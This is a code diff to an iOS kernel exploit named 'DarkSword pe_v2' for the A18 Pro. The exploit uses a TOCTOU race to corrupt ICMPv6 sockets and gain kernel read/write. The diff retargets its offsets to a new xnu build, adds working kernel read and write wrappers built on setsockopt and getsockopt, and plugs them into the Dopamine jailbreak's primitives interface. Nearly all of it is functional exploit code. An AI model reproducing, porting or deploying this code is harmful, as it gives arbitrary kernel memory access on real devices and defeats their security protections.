@@ -4,10 +4,10 @@
 //  Dopamine kernel-type exploit bundle: TOCTOU race → ICMPv6 socket
 //  corruption → early kernel r/w → kernel_base discovery.
 //
-//  Target: A18 Pro (t8140), iOS 26.0 (xnu-11417), ARM64
+//  Target: A18 Pro (t8140), iOS 26.0 (xnu-12377), ARM64
 //
 //  Ported from: d1y/cyanide-ios kexploit_opa334.m (pe_v2 path)
-//  Offsets: W0lfSword verified values for xnu-11417 (2026-08-31)
+//  Offsets: W0lfSword verified values for xnu-12377 (2026-08-31)
 //
 
 #import <Foundation/Foundation.h>
@@ -79,7 +79,7 @@ kern_return_t mach_vm_deallocate(vm_map_t target, mach_vm_address_t address,
 #define PHYSICAL_OOB_CORRUPT_RETRY_LIMIT 8
 #define MAX_MLOCK                      4096
 
-// ===== Kernel struct field offsets — iOS 26.0 (xnu-11417) =====
+// ===== Kernel struct field offsets — iOS 26.0 (xnu-12377) =====
 // Source: W0lfSword XPF-verified values (2026-08-31)
 
 static uint64_t off_inpcb_inp_depend6_inp6_icmp6filt = 0x148;
@@ -90,6 +90,43 @@ static uint64_t off_inpcb_inp_list_le_next            = 0x20;
 static uint64_t off_inpcb_inp_pcbinfo                 = 0x38;
 static uint64_t off_inpcbinfo_ipi_zone                = 0x68;
 static uint64_t off_kalloc_type_view_kt_zv_zv_name    = 0x10;
+
+// ===== Dopamine exploit plugin interface =====
+// From BaseBin/libjailbreak/src/primitives_external.h + info.h
+
+typedef struct {
+    uint64_t unk;
+    uint64_t x[29];
+    uint64_t fp, lr, sp, pc;
+    uint32_t cpsr;
+    uint64_t other[70];
+} kRegisterState;
+
+typedef void (^kernel_map_accessor)(void *ptr);
+
+struct kernel_primitives {
+    int (*kreadbuf)(uint64_t kaddr, void *output, size_t size);
+    int (*kwritebuf)(uint64_t kaddr, const void *input, size_t size);
+    int (*physreadbuf)(uint64_t physaddr, void *output, size_t size);
+    int (*physwritebuf)(uint64_t physaddr, const void *input, size_t size);
+    unsigned krwMinSafeReadSize;
+    uint64_t (*kcall)(uint64_t func, int argc, const uint64_t *argv);
+    void (*kexec)(kRegisterState *state);
+    int (*kalloc_global)(uint64_t *addr, uint64_t size);
+    int (*kalloc_local)(uint64_t *addr, uint64_t size);
+    int (*kfree_global)(uint64_t addr, uint64_t size);
+    int (*kmap)(uint64_t pa, uint64_t size, void **uaddr);
+    int (*physaccess_mapped)(uint64_t pa, uint64_t size, kernel_map_accessor accessorBlock);
+    uint64_t (*vtophys)(uint64_t ttep, uint64_t va);
+    uint64_t (*phystokv)(uint64_t pa);
+};
+
+extern struct kernel_primitives gPrimitives;
+
+struct system_info {
+    struct { uint64_t slide; uint64_t staticBase; } kernelConstant;
+};
+extern struct system_info gSystemInfo;
 
 // ===== Fatal error handling =====
 
@@ -827,6 +864,73 @@ static void early_kwrite64(uint64_t where, uint64_t what) {
     early_kwrite32bytes(where, writeBuf);
 }
 
+// ===== Dopamine kreadbuf/kwritebuf — safe wrappers (no longjmp) =====
+
+static int ds_kreadbuf(uint64_t kaddr, void *output, size_t size) {
+    uint8_t tmp[EARLY_KRW_LENGTH];
+    uint8_t cd[EARLY_KRW_LENGTH];
+    uint8_t *out = (uint8_t *)output;
+    size_t done = 0;
+    while (done < size) {
+        size_t chunk = size - done;
+        if (chunk > EARLY_KRW_LENGTH) chunk = EARLY_KRW_LENGTH;
+        if (!is_kaddr_valid(kaddr + done)) return -1;
+        pthread_mutex_lock(&krwLock);
+        memset(cd, 0, EARLY_KRW_LENGTH);
+        *(uint64_t *)cd = kaddr + done;
+        if (setsockopt(controlSocket, IPPROTO_ICMPV6, ICMP6_FILTER,
+                       cd, EARLY_KRW_LENGTH) != 0) {
+            pthread_mutex_unlock(&krwLock);
+            return -1;
+        }
+        socklen_t rlen = EARLY_KRW_LENGTH;
+        if (getsockopt(rwSocket, IPPROTO_ICMPV6, ICMP6_FILTER,
+                       tmp, &rlen) != 0) {
+            pthread_mutex_unlock(&krwLock);
+            return -1;
+        }
+        pthread_mutex_unlock(&krwLock);
+        memcpy(out + done, tmp, chunk);
+        done += EARLY_KRW_LENGTH;
+    }
+    return 0;
+}
+
+static int ds_kwritebuf(uint64_t kaddr, const void *input, size_t size) {
+    const uint8_t *in = (const uint8_t *)input;
+    uint8_t tmp[EARLY_KRW_LENGTH];
+    uint8_t cd[EARLY_KRW_LENGTH];
+    size_t done = 0;
+    while (done < size) {
+        size_t chunk = size - done;
+        if (chunk > EARLY_KRW_LENGTH) chunk = EARLY_KRW_LENGTH;
+        if (!is_kaddr_valid(kaddr + done)) return -1;
+        pthread_mutex_lock(&krwLock);
+        memset(cd, 0, EARLY_KRW_LENGTH);
+        *(uint64_t *)cd = kaddr + done;
+        if (setsockopt(controlSocket, IPPROTO_ICMPV6, ICMP6_FILTER,
+                       cd, EARLY_KRW_LENGTH) != 0) {
+            pthread_mutex_unlock(&krwLock);
+            return -1;
+        }
+        socklen_t rlen = EARLY_KRW_LENGTH;
+        if (getsockopt(rwSocket, IPPROTO_ICMPV6, ICMP6_FILTER,
+                       tmp, &rlen) != 0) {
+            pthread_mutex_unlock(&krwLock);
+            return -1;
+        }
+        memcpy(tmp, in + done, chunk);
+        if (setsockopt(rwSocket, IPPROTO_ICMPV6, ICMP6_FILTER,
+                       tmp, EARLY_KRW_LENGTH) != 0) {
+            pthread_mutex_unlock(&krwLock);
+            return -1;
+        }
+        pthread_mutex_unlock(&krwLock);
+        done += EARLY_KRW_LENGTH;
+    }
+    return 0;
+}
+
 // ===== find_and_corrupt_socket =====
 
 static int find_and_corrupt_socket(mach_port_t memoryObject,
@@ -1346,10 +1450,17 @@ static int find_kernel_base(void) {
         }
     }
 
-    if ((g_kernel_base >> 48) == 0xFFFE)
-        g_kernel_slide = g_kernel_base - 0xfffffe0007004000ULL;
-    else
-        g_kernel_slide = g_kernel_base - 0xfffffff007004000ULL;
+    uint64_t staticBase = gSystemInfo.kernelConstant.staticBase;
+    if (staticBase && is_kaddr_valid(staticBase)) {
+        g_kernel_slide = g_kernel_base - staticBase;
+        printf("[+] slide via gSystemInfo.staticBase=%#llx\n", staticBase);
+    } else {
+        if ((g_kernel_base >> 48) == 0xFFFE)
+            g_kernel_slide = g_kernel_base - 0xfffffe0007004000ULL;
+        else
+            g_kernel_slide = g_kernel_base - 0xfffffff007004000ULL;
+        printf("[+] slide via hardcoded staticBase\n");
+    }
 
     printf("[+] kernel_base:  %#llx\n", g_kernel_base);
     printf("[+] kernel_slide: %#llx\n", g_kernel_slide);
@@ -1365,7 +1476,7 @@ int exploit_init(const char *flavor) {
     printf("============================================\n");
     printf("[DS] DarkSword pe_v2 — A18 Pro kernel exploit\n");
     printf("[DS] flavor=%s\n", flavor ? flavor : "(null)");
-    printf("[DS] Offsets: iOS 26.0 (xnu-11417)\n");
+    printf("[DS] Offsets: iOS 26.0 (xnu-12377)\n");
     printf("[DS]   icmp6filt=%#llx chksum=%#llx socket=%#llx\n",
            off_inpcb_inp_depend6_inp6_icmp6filt,
            off_inpcb_inp_depend6_inp6_chksum,
@@ -1432,6 +1543,20 @@ int exploit_init(const char *flavor) {
     printf("[DS] control_pcb  = %#llx\n", controlSocketPcb);
     printf("[DS] rw_pcb       = %#llx\n", rwSocketPcb);
     printf("============================================\n");
+
+    gPrimitives.kreadbuf = ds_kreadbuf;
+    gPrimitives.kwritebuf = ds_kwritebuf;
+    gPrimitives.krwMinSafeReadSize = 0x20;
+    gSystemInfo.kernelConstant.slide = g_kernel_slide;
+
+    uint64_t verifyVal = 0;
+    int verifyRet = ds_kreadbuf(g_kernel_base, &verifyVal, sizeof(verifyVal));
+    printf("[DS] gPrimitives kreadbuf=%p kwritebuf=%p\n",
+           (void *)(uintptr_t)ds_kreadbuf,
+           (void *)(uintptr_t)ds_kwritebuf);
+    printf("[DS] verify kreadbuf(%#llx) = %#llx (ret=%d)\n",
+           g_kernel_base, verifyVal, verifyRet);
+    printf("[DS] gSystemInfo.kernelConstant.slide = %#llx\n", g_kernel_slide);
     fflush(stdout);
 
     return 0;
